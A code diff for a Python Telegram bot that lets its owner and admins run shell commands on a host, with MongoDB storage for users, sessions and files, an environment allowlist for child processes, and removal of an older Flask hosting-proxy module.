+def mongo_update_stats(user_id, command):
+    if not MONGO_ENABLED:
+        return False
+    try:
+        users_col.update_one(
+            {"user_id": user_id},
+            {
+                "$inc": {"commands": 1},
+                "$set": {"last_command": command[:100], "last_active": datetime.now()}
+            }
+        )
+        stats_col.insert_one({
+            "user_id": user_id,
+            "command": command[:100],
+            "timestamp": datetime.now()
+        })
+        return True
+    except Exception as e:
+        logger.error(f"Mongo update stats error: {e}")
+        return False
+
+def mongo_save_session(session_id, user_id, command):
+    if not MONGO_ENABLED:
+        return False
+    try:
+        sessions_col.insert_one({
+            "session_id": session_id,
+            "user_id": user_id,
+            "command": command[:200],
+            "start_time": datetime.now(),
+            "status": "active"
+        })
+        return True
+    except Exception as e:
+        logger.error(f"Mongo save session error: {e}")
+        return False
+
+def mongo_update_session(session_id, status, output=None):
+    if not MONGO_ENABLED:
+        return False
+    try:
+        update_data = {"status": status, "end_time": datetime.now()}
+        if output:
+            update_data["output"] = output[:1000]
+        sessions_col.update_one({"session_id": session_id}, {"$set": update_data})
+        return True
+    except Exception as e:
+        logger.error(f"Mongo update session error: {e}")
+        return False
+
+def mongo_save_alert(alert_type, message, user_id=None):
+    if not MONGO_ENABLED:
+        system_alerts.append({
+            'type': alert_type,
+            'message': message,
+            'time': datetime.now().strftime("%H:%M:%S")
+        })
+        if len(system_alerts) > MAX_ALERTS:
+            system_alerts.pop(0)
+        return False
+    try:
+        alerts_col.insert_one({
+            "type": alert_type,
+            "message": message,
+            "user_id": user_id,
+            "timestamp": datetime.now()
+        })
+        alerts_col.delete_many({"timestamp": {"$lt": datetime.now() - timedelta(days=7)}})
+        return True
+    except Exception as e:
+        logger.error(f"Mongo save alert error: {e}")
+        return False
+
+def mongo_get_users(limit=100):
+    if not MONGO_ENABLED:
+        return user_stats
+    try:
+        users = {}
+        for user in users_col.find().limit(limit):
+            users[str(user["user_id"])] = {
+                "username": user.get("username", "Unknown"),
+                "commands": user.get("commands", 0),
+                "first_seen": user.get("first_seen", datetime.now()).isoformat(),
+                "last_seen": user.get("last_seen", datetime.now()).isoformat()
+            }
+        return users
+    except Exception as e:
+        logger.error(f"Mongo get users error: {e}")
+        return user_stats
+
+def mongo_get_admins():
+    if not MONGO_ENABLED:
+        return admins
+    try:
+        admin_list = set()
+        for admin in admins_col.find():
+            admin_list.add(admin["user_id"])
+        if MAIN_ADMIN_ID not in admin_list:
+            admin_list.add(MAIN_ADMIN_ID)
+        return admin_list
+    except Exception as e:
+        logger.error(f"Mongo get admins error: {e}")
+        return admins
+
+def mongo_save_admin(user_id, username=None):
+    if not MONGO_ENABLED:
+        admins.add(user_id)
+        return True
+    try:
+        admins_col.update_one(
+            {"user_id": user_id},
+            {"$set": {"username": username, "added_at": datetime.now()}},
+            upsert=True
+        )
+        return True
+    except Exception as e:
+        logger.error(f"Mongo save admin error: {e}")
+        return False
+
+def mongo_remove_admin(user_id):
+    if not MONGO_ENABLED:
+        admins.discard(user_id)
+        return True
+    try:
+        admins_col.delete_one({"user_id": user_id})
+        return True
+    except Exception as e:
+        logger.error(f"Mongo remove admin error: {e}")
+        return False
+
+def mongo_get_stats():
+    if not MONGO_ENABLED:
+        return {}
+    try:
+        total_users = users_col.count_documents({})
+        total_commands = stats_col.count_documents({})
+        active_sessions_count = sessions_col.count_documents({"status": "active"})
+        total_admins = admins_col.count_documents({})
+        return {
+            "total_users": total_users,
+            "total_commands": total_commands,
+            "active_sessions": active_sessions_count,
+            "total_admins": total_admins
+        }
+    except Exception as e:
+        logger.error(f"Mongo get stats error: {e}")
+        return {}
+
+# ========== MONGODB FILE STORAGE ==========
+def mongo_save_file(user_id, filename, filepath, content):
+    """Save file content to MongoDB (upsert by user_id + filename)."""
+    if not MONGO_ENABLED:
+        return False
+    try:
+        files_col.update_one(
+            {"user_id": user_id, "filename": filename},
+            {"$set": {
+                "filepath": filepath,
+                "content": content,
+                "size": len(content.encode("utf-8")),
+                "updated_at": datetime.now()
+            }, "$setOnInsert": {"created_at": datetime.now()}},
+            upsert=True
+        )
+        logger.info(f"✅ File saved to MongoDB: {filename} (user {user_id})")
+        return True
+    except Exception as e:
+        logger.error(f"Mongo save file error: {e}")
+        return False
+
+def mongo_get_file(user_id, filename):
+    """Get file content from MongoDB. Returns content string or None."""
+    if not MONGO_ENABLED:
+        return None
+    try:
+        doc = files_col.find_one({"user_id": user_id, "filename": filename})
+        return doc.get("content") if doc else None
+    except Exception as e:
+        logger.error(f"Mongo get file error: {e}")
+        return None
+
+def mongo_get_user_files(user_id):
+    """List all files saved in MongoDB for a user."""
+    if not MONGO_ENABLED:
+        return []
+    try:
+        return list(files_col.find(
+            {"user_id": user_id},
+            {"filename": 1, "size": 1, "updated_at": 1, "_id": 0}
+        ).sort("updated_at", -1))
+    except Exception as e:
+        logger.error(f"Mongo get user files error: {e}")
+        return []
+
+def mongo_delete_file(user_id, filename):
+    """Delete a file from MongoDB."""
+    if not MONGO_ENABLED:
+        return False
+    try:
+        result = files_col.delete_one({"user_id": user_id, "filename": filename})
+        return result.deleted_count > 0
+    except Exception as e:
+        logger.error(f"Mongo delete file error: {e}")
+        return False
+
+def mongo_restore_files(user_id):
+    """Restore all MongoDB files to filesystem for a user (called on startup)."""
+    if not MONGO_ENABLED:
+        return 0
+    try:
+        user_dir = get_user_directory(user_id)
+        restored = 0
+        for doc in files_col.find({"user_id": user_id}):
+            filepath = os.path.join(user_dir, doc["filename"])
+            # Always restore from MongoDB (source of truth)
+            with open(filepath, 'w', encoding='utf-8') as f:
+                f.write(doc.get("content", ""))
+            restored += 1
+        if restored:
+            logger.info(f"✅ Restored {restored} file(s) from MongoDB for user {user_id}")
+        return restored
+    except Exception as e:
+        logger.error(f"Mongo restore files error: {e}")
+        return 0
+
+# ========== DATA LOAD/SAVE ==========
+def load_data():
+    global admins, user_stats, authorized_users
+    
+    if MONGO_ENABLED:
+        admin_set = mongo_get_admins()
+        if admin_set:
+            admins = admin_set
+        else:
+            admins = {MAIN_ADMIN_ID}
+            mongo_save_admin(MAIN_ADMIN_ID)
+        
+        user_stats.update(mongo_get_users())
+        logger.info(f"Data loaded from MongoDB. Admins: {len(admins)}, Users: {len(user_stats)}")
+
+        # Restore all user files from MongoDB to filesystem
+        total_restored = 0
+        for uid_str in user_stats:
+            try:
+                total_restored += mongo_restore_files(int(uid_str))
+            except Exception as e:
+                logger.error(f"Restore error for {uid_str}: {e}")
+        # Also restore for admins who may not be in user_stats yet
+        for uid in admins:
+            if str(uid) not in user_stats:
+                total_restored += mongo_restore_files(uid)
+        if total_restored:
+            logger.info(f"✅ Total files restored from MongoDB: {total_restored}")
+    else:
         try:
-            proc.wait(timeout=5)
-        except subprocess.TimeoutExpired:
-            proc.kill()
-    except Exception:
-        pass
-    return True
+            DATA_FILE = "bot_data.json"
+            if os.path.exists(DATA_FILE):
+                with open(DATA_FILE, 'r') as f:
+                    data = json.load(f)
+                    admins = set(data.get('admins', []))
+                    user_stats = data.get('user_stats', {})
+                    authorized_users = set(data.get('authorized_users', []))
+            admins.add(MAIN_ADMIN_ID)
+            logger.info(f"Data loaded from file. Admins: {len(admins)}")
+        except Exception as e:
+            logger.error(f"Load data failed: {e}")
+            admins = {MAIN_ADMIN_ID}
+            user_stats = {}
+            authorized_users = set()
 
+def save_data():
+    if MONGO_ENABLED:
+        return
+    try:
+        DATA_FILE = "bot_data.json"
+        data = {
+            'admins': list(admins),
+            'user_stats': user_stats,
+            'authorized_users': list(authorized_users)
+        }
+        with open(DATA_FILE, 'w') as f:
+            json.dump(data, f, indent=2)
+        logger.info("Data saved to file")
+    except Exception as e:
+        logger.error(f"Save data failed: {e}")
 
-@app.route("/api/projects/<project_id>/stop", methods=["POST"])
-@login_required
-def api_stop_project(project_id):
-    stopped = _stop_process(project_id)
-    if not stopped:
-        return jsonify({"error": "not running"}), 400
-    return jsonify({"ok": True})
+# ========== HELPER FUNCTIONS ==========
+def get_user_directory(user_id):
+    path = os.path.join(USER_DATA_DIR, str(user_id))
+    os.makedirs(path, exist_ok=True)
+    return path
 
+def is_admin(user_id):
+    return str(user_id) == str(MAIN_ADMIN_ID) or user_id in admins
 
-@app.route("/api/projects/<project_id>/logs", methods=["GET"])
-@login_required
-def api_get_logs(project_id):
-    lp = log_path_for(project_id)
-    if not lp.exists():
-        return jsonify({"log": "", "running": project_id in RUNNING})
-    text = lp.read_text(encoding="utf-8", errors="replace")
-    tail = text[-100_000:]
-    return jsonify({"log": tail, "running": project_id in RUNNING})
+def is_authorized(user_id):
+    return is_admin(user_id)
 
+def sanitize_path(user_id, path):
+    user_dir = get_user_directory(user_id)
+    if not os.path.isabs(path):
+        clean_path = os.path.join(user_dir, path)
+    else:
+        clean_path = path
+    clean_path = os.path.normpath(clean_path)
+    if not clean_path.startswith(os.path.abspath(user_dir)):
+        return None
+    return clean_path
 
-@app.route("/api/projects/<project_id>/logs/clear", methods=["POST"])
-@login_required
-def api_clear_logs(project_id):
-    lp = log_path_for(project_id)
-    if lp.exists():
-        lp.write_text("")
-    return jsonify({"ok": True})
+def get_user_dict(user_id, dict_obj):
+    if user_id not in dict_obj:
+        dict_obj[user_id] = {}
+    return dict_obj[user_id]
 
+def generate_session_id():
+    return str(uuid.uuid4())
 
-@app.route("/api/projects/<project_id>/status", methods=["GET"])
-@login_required
-def api_get_status(project_id):
-    return jsonify({"running": project_id in RUNNING})
+def get_system_stats():
+    try:
+        cpu_percent = psutil.cpu_percent(interval=0.1)
+        cpu_bars = int(cpu_percent / 10)
+        cpu_bar = "▒" * cpu_bars + "░" * (10 - cpu_bars)
+        
+        memory = psutil.virtual_memory()
+        mem_percent = memory.percent
+        mem_bars = int(mem_percent / 10)
+        mem_bar = "▒" * mem_bars + "░" * (10 - mem_bars)
+        
+        disk = psutil.disk_usage('/')
+        disk_percent = disk.percent
+        disk_bars = int(disk_percent / 10)
+        disk_bar = "▒" * disk_bars + "░" * (10 - disk_bars)
+        
+        boot_time = datetime.fromtimestamp(psutil.boot_time())
+        uptime = datetime.now() - boot_time
+        
+        return {
+            'cpu': cpu_percent,
+            'cpu_bar': cpu_bar,
+            'memory': mem_percent,
+            'memory_bar': mem_bar,
+            'disk': disk_percent,
+            'disk_bar': disk_bar,
+            'uptime': str(uptime).split('.')[0],
+            'processes': len(psutil.pids()),
+            'boot_time': boot_time.strftime("%Y-%m-%d %H:%M:%S")
+        }
+    except Exception as e:
+        logger.error(f"Stats error: {e}")
+        return {
+            'cpu': 0, 'cpu_bar': "░"*10,
+            'memory': 0, 'memory_bar': "░"*10,
+            'disk': 0, 'disk_bar': "░"*10,
+            'uptime': "N/A", 'processes': 0, 'boot_time': "N/A"
+        }
 
-
-@app.route("/api/ping-config", methods=["GET"])
-@login_required
-def api_ping_config():
-    return jsonify({
-        "ping_url": PING_URL,
-        "ping_interval": PING_INTERVAL,
-        "enabled": bool(PING_URL),
+def add_system_alert(alert_type, message, user_id=None):
+    mongo_save_alert(alert_type, message, user_id)
+    system_alerts.append({
+        'type': alert_type,
+        'message': message,
+        'time': datetime.now().strftime("%H:%M:%S")
     })
+    if len(system_alerts) > MAX_ALERTS:
+        system_alerts.pop(0)
 
+def update_user_stats(user_id, username, command=None):
+    user_id_str = str(user_id)
+    
+    if MONGO_ENABLED:
+        mongo_save_user(user_id, username)
+        if command:
+            mongo_update_stats(user_id, command)
+    
+    if user_id_str not in user_stats:
+        user_stats[user_id_str] = {
+            'commands': 0,
+            'first_seen': datetime.now().isoformat(),
+            'username': username,
+            'user_id': user_id
+        }
+    user_stats[user_id_str]['commands'] += 1
+    user_stats[user_id_str]['last_seen'] = datetime.now().isoformat()
+    user_stats[user_id_str]['username'] = username
+    
+    if not MONGO_ENABLED:
+        save_data()
 
-# --------------------------------------------------------------------------
-# ZIP download
-# --------------------------------------------------------------------------
-
-@app.route("/api/projects/<project_id>/download")
-@login_required
-def api_download_project(project_id):
-    db = get_mongo()
-    proj = db.projects.find_one({"_id": project_id}, {"name": 1})
-    name = ((proj["name"] if proj else project_id) or project_id).replace(" ", "_")
-
-    buf = io.BytesIO()
-    with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
-        for doc in mongo_list_files(project_id):
-            # Don't include session files in downloads
-            if doc["path"].endswith(".session") or doc["path"].endswith(".session-journal"):
-                continue
-            zf.writestr(doc["path"], doc.get("content", ""))
-    buf.seek(0)
-    return send_file(
-        buf, mimetype="application/zip", as_attachment=True,
-        download_name=f"{name}.zip",
-    )
-
-
-# --------------------------------------------------------------------------
-# Public URL proxy — with HTML URL-rewriting shim injection
-# --------------------------------------------------------------------------
-
-HOP_BY_HOP_HEADERS = {
-    "connection", "keep-alive", "proxy-authenticate", "proxy-authorization",
-    "te", "trailers", "transfer-encoding", "upgrade", "content-encoding", "content-length",
+# ========== HOSTED PROCESS ENVIRONMENT ==========
+# pty.fork() inherits the complete environment of this control bot. Without
+# filtering, hosted Telegram scripts can read BOT_TOKEN with os.getenv() and
+# accidentally start on the same bot. Keep only normal runtime variables and
+# require every hosted bot to receive its own token explicitly.
+CHILD_ENV_ALLOWLIST = {
+    "PATH",
+    "HOME",
+    "USER",
+    "LOGNAME",
+    "SHELL",
+    "LANG",
+    "LC_ALL",
+    "LC_CTYPE",
+    "TERM",
+    "TMPDIR",
+    "TMP",
+    "TEMP",
+    "PREFIX",       # Termux runtime prefix
+    "PYTHONUNBUFFERED",
+    "PYTHONIOENCODING",
 }
 
-_PROXY_SHIM_TPL = """<script>
-(function(){{
-  var B='{base}';
-  function fix(u){{
-    if(typeof u==='string'&&u.startsWith('/')&&!u.startsWith(B)&&!u.startsWith('//'))
-      return B+u;
-    return u;
-  }}
-  var _f=window.fetch;
-  window.fetch=function(u,o){{return _f.call(this,fix(u),o);}};
-  var _xo=XMLHttpRequest.prototype.open;
-  XMLHttpRequest.prototype.open=function(m,u){{
-    arguments[1]=fix(u);return _xo.apply(this,arguments);
-  }};
-  function patchDOM(){{
-    document.querySelectorAll('form[action]').forEach(function(f){{
-      f.action=fix(f.getAttribute('action'));
-    }});
-    document.querySelectorAll('a[href]').forEach(function(a){{
-      var h=a.getAttribute('href');
-      if(h&&h.startsWith('/')&&!h.startsWith(B)&&!h.startsWith('//'))
-        a.href=B+h;
-    }});
-  }}
-  if(document.readyState==='loading')
-    document.addEventListener('DOMContentLoaded',patchDOM);
-  else patchDOM();
-  if(window.MutationObserver){{
-    new MutationObserver(function(muts){{
-      muts.forEach(function(m){{
-        m.addedNodes.forEach(function(n){{
-          if(n.querySelectorAll){{
-            n.querySelectorAll('form[action],a[href]').forEach(function(el){{
-              if(el.tagName==='FORM')el.action=fix(el.getAttribute('action'));
-              else{{var h=el.getAttribute('href');if(h&&h.startsWith('/')&&!h.startsWith(B)&&!h.startsWith('//'))el.href=B+h;}}
-            }});
-          }}
-        }});
-      }});
-    }}).observe(document.documentElement,{{childList:true,subtree:true}});
-  }}
-}})();
-</script>"""
+def get_hosted_process_env():
+    """Return a safe environment for code launched by the hosting bot."""
+    return {
+        key: value
+        for key, value in os.environ.items()
+        if key in CHILD_ENV_ALLOWLIST
+    }
 
-
-def _inject_proxy_shim(html: str, ident: str) -> str:
-    base = f"/pub/{ident}"
-    base_tag = f'<base href="{base}/">'
-    shim = _PROXY_SHIM_TPL.format(base=base)
-    inject = base_tag + shim
-    for tag in ("<head>", "<Head>", "<HEAD>"):
-        if tag in html:
-            return html.replace(tag, tag + inject, 1)
-    for tag in ("</head>", "</Head>", "</HEAD>"):
-        if tag in html:
-            return html.replace(tag, inject + tag, 1)
-    return inject + html
-
-
-def _find_project_by_ident(ident: str):
-    db = get_mongo()
-    proj = db.projects.find_one({"$or": [{"slug": ident}, {"_id": ident}]})
-    if proj:
-        proj["id"] = proj.pop("_id")
-    return proj
-
-
-def _proc_alive(project_id: str) -> bool:
-    with RUNNING_LOCK:
-        entry = RUNNING.get(project_id)
-    if not entry:
-        return False
-    proc = entry.get("proc")
-    return proc is not None and proc.poll() is None
-
-
-def _proxy_request(project, subpath, ident):
-    pid = project["id"]
-
-    if pid not in RUNNING:
-        return Response(
-            "⚠️  This project isn't running right now.\n"
-            "Open it in CodeHost and hit ▶ Run, then reload this URL.",
-            status=503, mimetype="text/plain",
-        )
-
-    port = project["internal_port"]
-    target_url = f"http://127.0.0.1:{port}/{subpath}"
-    if request.query_string:
-        target_url += "?" + request.query_string.decode("utf-8")
-
-    headers = {k: v for k, v in request.headers.items() if k.lower() != "host"}
-
-    last_conn_err = None
-    for attempt in range(4):
+def run_cmd(cmd, user_id, chat_id, session_id):
+    def task():
         try:
-            upstream = requests.request(
-                method=request.method,
-                url=target_url,
-                headers=headers,
-                data=request.get_data(),
-                cookies=request.cookies,
-                allow_redirects=False,
-                timeout=30,
-            )
-            last_conn_err = None
-            break
-        except requests.exceptions.ConnectionError as exc:
-            last_conn_err = exc
-            if attempt < 3:
-                time.sleep(2)
-        except requests.exceptions.Timeout:
-            return Response("⚠️  Upstream project timed out.", status=504, mimetype="text/plain")
+            proc_dict = get_user_dict(user_id, processes)
+            sess_dict = get_user_dict(user_id, active_sessions)
+            input_dict = get_user_dict(user_id, input_wait)
+            user_dir = get_user_directory(user_id)
+            
+            pid, fd = pty.fork()
+            if pid == 0:
+                os.chdir(user_dir)
+                # Never use os.execvp here: it would pass the control bot's
+                # complete environment, including BOT_TOKEN, to hosted code.
+                child_env = get_hosted_process_env()
+                child_env["PWD"] = user_dir
+                os.execvpe("bash", ["bash", "-c", cmd], child_env)
+            else:
+                proc_dict[session_id] = (pid, fd, datetime.now().strftime("%H:%M:%S"), cmd)
+                sess_dict[session_id] = time.time()
+                
+                mongo_save_session(session_id, user_id, cmd)
 
-    if last_conn_err is not None:
-        if not _proc_alive(pid):
-            return Response(
-                "⚠️  Project process crashed during startup — check the logs.\n\n"
-                "Most common causes:\n"
-                "  • Missing environment variables (API_ID, API_HASH, STRING_SESSION, etc.)\n"
-                "    → Open CodeHost → your project → Env tab → add the required vars → re-run.\n"
-                "  • Syntax error or missing dependency in your code.\n"
-                "    → Check the Logs panel in CodeHost for the full error traceback.\n",
-                status=502, mimetype="text/plain",
-            )
-        return Response(
-            "⚠️  Project is still starting up — port not accepting connections yet.\n"
-            "Wait a few seconds and reload this page.\n\n"
-            "If this persists, check the Logs panel in CodeHost for errors.",
-            status=502, mimetype="text/plain",
-        )
+                try:
+                    while True:
+                        rlist, _, _ = select.select([fd], [], [], 0.1)
+                        if fd in rlist:
+                            try:
+                                out = os.read(fd, 1024).decode(errors="ignore")
+                            except OSError:
+                                break
+                            if out:
+                                for i in range(0, len(out), 3500):
+                                    try:
+                                        bot.send_message(chat_id, f"```\n{out[i:i+3500]}\n```", parse_mode="Markdown")
+                                    except:
+                                        pass
+                            if out.strip().endswith(":"):
+                                input_dict[session_id] = fd
+                        try:
+                            os.kill(pid, 0)
+                        except OSError:
+                            break
+                        time.sleep(0.1)
+                except Exception as e:
+                    logger.error(f"Command error: {e}")
+                finally:
+                    mongo_update_session(session_id, "completed")
+                    if session_id in proc_dict:
+                        del proc_dict[session_id]
+                    if session_id in input_dict:
+                        del input_dict[session_id]
+                    if session_id in sess_dict:
+                        del sess_dict[session_id]
+                    try:
+                        os.close(fd)
+                    except:
+                        pass
+        except Exception as e:
+            try:
+                bot.send_message(chat_id, f"❌ Error: {str(e)[:200]}")
+            except:
+                pass
+    threading.Thread(target=task, daemon=True).start()
 
-    loc = upstream.headers.get("Location", "")
-    if loc and loc.startswith("/") and not loc.startswith(f"/pub/{ident}"):
-        upstream.headers["Location"] = f"/pub/{ident}{loc}"
+# ========== KEYBOARDS ==========
+def main_menu_keyboard(is_admin_user=False):
+    markup = types.ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
+    buttons = [
+        "📁 ls -la", "📂 pwd", "💿 df -h", "📊 system stats",
+        "📝 nano", "🛑 stop", "🗑️ clear", "📁 my files",
+        "ℹ️ my info", "📜 ps aux", "🌐 ifconfig",
+        "🔄 ping google.com -c 2", "📤 upload zip"
+    ]
+    if is_admin_user:
+        buttons.extend(["👑 admin panel", "📈 performance"])
+    markup.add(*buttons)
+    return markup
 
-    response_headers = []
-    seen = set()
-    for k, v in upstream.raw.headers.items():
-        kl = k.lower()
-        if kl in HOP_BY_HOP_HEADERS:
-            continue
-        if kl == "location":
-            if "location" not in seen:
-                response_headers.append(("Location", upstream.headers.get("Location", v)))
-                seen.add("location")
-            continue
-        if kl == "set-cookie":
-            v = re.sub(r';\s*[Pp]ath=[^;,]+', '; Path=/', v)
-            if 'path=' not in v.lower():
-                v = v.rstrip(';') + '; Path=/'
-        response_headers.append((k, v))
-
-    content_type = upstream.headers.get("content-type", "")
-
-    if not subpath and upstream.status_code in (404, 405):
-        admin_url = f"/pub/{ident}/admin"
-        return redirect(admin_url, 302)
-
-    if "text/html" in content_type:
-        try:
-            html = upstream.content.decode(upstream.encoding or "utf-8", errors="replace")
-            html = _inject_proxy_shim(html, ident)
-            return Response(html, status=upstream.status_code, headers=response_headers,
-                            content_type="text/html; charset=utf-8")
-        except Exception:
-            pass
-
-    return Response(upstream.content, status=upstream.status_code, headers=response_headers)
-
-
-def _proxy_not_found(ident: str):
-    host = request.host_url.rstrip("/")
-    body = (
-        f"⚠️  No project found at /pub/{ident}/\n\n"
-        f"Possible reasons:\n"
-        f"  1. URL name not set yet.\n"
-        f"     → Open CodeHost admin → your project → Settings\n"
-        f"       → set 'Public URL name' to '{ident}' and click Set.\n\n"
-        f"  2. Project created before auto-slug was added (URL uses UUID).\n"
-        f"     → Go to {host}/admin → open your project\n"
-        f"       → the correct URL is shown in the URL bar at the top.\n\n"
-        f"  3. Typo in the URL — double-check spelling.\n"
+def admin_keyboard():
+    markup = types.InlineKeyboardMarkup(row_width=2)
+    markup.add(
+        types.InlineKeyboardButton("📊 System Status", callback_data="status"),
+        types.InlineKeyboardButton("🛑 Stop All", callback_data="stop_all"),
+        types.InlineKeyboardButton("👥 Admin List", callback_data="admin_list"),
+        types.InlineKeyboardButton("➕ Add Admin", callback_data="add_admin"),
+        types.InlineKeyboardButton("➖ Remove Admin", callback_data="remove_admin"),
+        types.InlineKeyboardButton("📁 Browse Files", callback_data="list_files"),
+        types.InlineKeyboardButton("📊 User Stats", callback_data="user_stats"),
+        types.InlineKeyboardButton("📈 Performance", callback_data="performance"),
+        types.InlineKeyboardButton("📤 ZIP Guide", callback_data="zip_guide"),
+        types.InlineKeyboardButton("🌐 Public URL", callback_data="public_url")
     )
-    return Response(body, status=404, mimetype="text/plain")
+    return markup
+
+# ========== MESSAGE HANDLERS ==========
+@bot.message_handler(commands=["start"])
+def start(m):
+    cid = m.chat.id
+    username = m.from_user.username or "Unknown"
+    first_name = m.from_user.first_name or "User"
+    
+    if not is_admin(cid):
+        bot.send_message(cid, f"""
+╭━━━━━━━━━━━━━━━✦
+│ 🚫 𝗔𝗖𝗖𝗘𝗦𝗦 𝗗𝗘𝗡𝗜𝗘𝗗
+╰━━━━━━━━━━━━━━━✦
+
+🔒 This bot is private.
+
+👑 Owner: {OWNER_NAME}
+🤖 Bot: {BOT_USERNAME}
+
+━━━━━━━━━━━━━━━━━━━━━━
+""")
+        return
+
+    authorized_users.add(cid)
+    update_user_stats(cid, username, "/start")
+    stats = get_system_stats()
+    mongo_stats = mongo_get_stats() if MONGO_ENABLED else {}
+    
+    welcome_msg = f"""
+    𝗥𝗔𝗝𝗙𝗙𝗟𝗜𝗩𝗘 𝗕𝗢𝗧
+▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬
+
+👋 Hello {first_name}!
+
+──────────────────
+📊 𝗦𝗬𝗦𝗧𝗘𝗠 𝗦𝗧𝗔𝗧𝗨𝗦
+──────────────────
+🖥️  CPU    : {stats['cpu_bar']}  {stats['cpu']:.1f}%
+💾  Memory : {stats['memory_bar']}  {stats['memory']:.1f}%
+💿  Disk   : {stats['disk_bar']}  {stats['disk']:.1f}%
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━
+📌 Type any Linux command
+📝 /nano filename - Edit files
+
+👑 Owner: {OWNER_NAME}
+🤖 Bot: {BOT_USERNAME}
+▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬
+"""
+    bot.send_message(cid, welcome_msg, parse_mode="Markdown", reply_markup=main_menu_keyboard(True))
+
+@bot.message_handler(commands=["admin"])
+def admin_panel(m):
+    cid = m.chat.id
+    if not is_admin(cid):
+        bot.send_message(cid, "🚫 Unauthorized")
+        return
+    bot.send_message(cid, "🔐 Admin Panel", reply_markup=admin_keyboard())
+
+@bot.message_handler(commands=["status"])
+def status_cmd(m):
+    cid = m.chat.id
+    if not is_admin(cid):
+        return
+    
+    stats = get_system_stats()
+    mongo_stats = mongo_get_stats() if MONGO_ENABLED else {}
+    total_processes = sum(len(procs) for procs in processes.values())
+    total_sessions = sum(len(sess) for sess in active_sessions.values())
+    total_users = len(set(active_sessions.keys()) | set(processes.keys()))
+    
+    status_msg = f"""
+📊 𝗦𝗬𝗦𝗧𝗘𝗠 𝗦𝗧𝗔𝗧𝗨𝗦
+▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬
+
+🖥️ CPU    : {stats['cpu_bar']} {stats['cpu']:.1f}%
+💾 Memory : {stats['memory_bar']} {stats['memory']:.1f}%
+💿 Disk   : {stats['disk_bar']} {stats['disk']:.1f}%
+
+⏱️ Uptime: {stats['uptime']}
+🔄 Processes: {stats['processes']}
+
+👥 USERS
+• Admins: {len(admins)}
+• Active: {total_users}
+• Sessions: {total_sessions}
+
+📊 DATABASE
+• MongoDB: {'✅ Connected' if MONGO_ENABLED else '❌ Disabled'}
+• Total Users: {mongo_stats.get('total_users', 0)}
+• Total Commands: {mongo_stats.get('total_commands', 0)}
+
+👑 Owner: {OWNER_NAME}
+▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬▬
+"""
+    bot.send_message(cid, status_msg, parse_mode="Markdown")
+
+@bot.message_handler(commands=["stop"])
+def stop_cmd(m):
+    cid = m.chat.id
+    if not is_admin(cid):
+        return
+
+    args = m.text.strip().split(maxsplit=1)
+    target = args[1].strip() if len(args) > 1 else None
+
+    proc_dict = get_user_dict(cid, processes)
+    stopped = 0
+    not_found = False
+
+    if target:
+        # Stop specific process by filename/command match
+        matched = []
+        for session_id, (pid, fd, start_time, cmd) in list(proc_dict.items()):
+            if target.lower() in cmd.lower():
+                matched.append((session_id, pid, fd, cmd))
+
+        if not matched:
+            bot.send_message(cid,
+                f"⚠️ No running process matching `{target}`\n\n"
+                f"Use /ps to list running processes.",
+                parse_mode="Markdown")
+            return
+
+        for session_id, pid, fd, cmd in matched:
+            try:
+                os.kill(pid, signal.SIGKILL)
+                stopped += 1
+            except:
+                pass
+            proc_dict.pop(session_id, None)
+
+        bot.send_message(cid,
+            f"✅ Stopped {stopped} process(es) matching `{target}`",
+            parse_mode="Markdown")
+    else:
+        # Stop all processes
+        for session_id in list(proc_dict.keys()):
+            try:
+                pid, fd, _, _ = proc_dict[session_id]
+                os.kill(pid, signal.SIGKILL)
+                stopped += 1
+            except:
+                pass
+            del proc_dict[session_id]
+
+        if stopped > 0:
+            bot.send_message(cid, f"✅ Stopped {stopped} process(es)!")
+        else:
+            bot.send_message(cid, "⚠️ No running processes.")
 
 
-@app.route("/pub/<ident>/", methods=["GET", "POST", "PUT", "PATCH", "DELETE", "OPTIONS"])
-def public_proxy_root(ident):
-    project = _find_project_by_ident(ident)
-    if not project:
-        return _proxy_not_found(ident)
-    return _proxy_request(project, "", ident)
+@bot.message_handler(commands=["myfiles"])
+def myfiles_cmd(m):
+    cid = m.chat.id
+    if not is_admin(cid):
+        return
+
+    files = mongo_get_user_files(cid)
+    if not files:
+        bot.send_message(cid, "📂 No files saved in MongoDB yet.\nUse `/nano filename` to create and save files.", parse_mode="Markdown")
+        return
+
+    lines = ["📦 *Files saved in MongoDB:*\n"]
+    for f in files:
+        name = f.get("filename", "?")
+        size = f.get("size", 0)
+        updated = f.get("updated_at", "")
+        if updated:
+            updated = updated.strftime("%d %b %H:%M") if hasattr(updated, 'strftime') else str(updated)[:16]
+        size_str = f"{size/1024:.1f} KB" if size >= 1024 else f"{size} B"
+        lines.append(f"📄 `{name}` — {size_str} — {updated}")
+
+    lines.append(f"\n✅ Total: {len(files)} file(s)")
+    lines.append("💡 Files auto-restore on bot restart")
+    bot.send_message(cid, "\n".join(lines), parse_mode="Markdown")
 
 
-@app.route("/pub/<ident>/<path:subpath>", methods=["GET", "POST", "PUT", "PATCH", "DELETE", "OPTIONS"])
-def public_proxy(ident, subpath):
-    project = _find_project_by_ident(ident)
-    if not project:
-        return _proxy_not_found(ident)
-    return _proxy_request(project, subpath, ident)
+@bot.message_handler(commands=["ps"])
+def ps_cmd(m):
+    cid = m.chat.id
+    if not is_admin(cid):
+        return
 
+    proc_dict = get_user_dict(cid, processes)
+    if not proc_dict:
+        bot.send_message(cid, "⚠️ No running processes.")
+        return
 
-# --------------------------------------------------------------------------
-# Health endpoints
-# --------------------------------------------------------------------------
+    lines = ["📋 *Running Processes*\n"]
+    for session_id, (pid, fd, start_time, cmd) in proc_dict.items():
+        short_id = session_id[:8]
+        lines.append(f"• `{cmd[:50]}` — started {start_time} (pid {pid})")
 
-@app.route("/healthz")
-def healthz():
-    return jsonify({"status": "ok", "time": datetime.now(timezone.utc).isoformat()})
+    lines.append(f"\n💡 Use `/stop filename` to stop a specific process")
+    bot.send_message(cid, "\n".join(lines), parse_mode="Markdown")
 
+@bot.message_handler(commands=["nano"])
+def nano_cmd(m):
+    cid = m.chat.id
+    if not is_admin(cid):
+        return
 
-@app.route("/ping")
-def ping():
-    return jsonify({"pong": True, "time": datetime.now(timezone.utc).isoformat()})
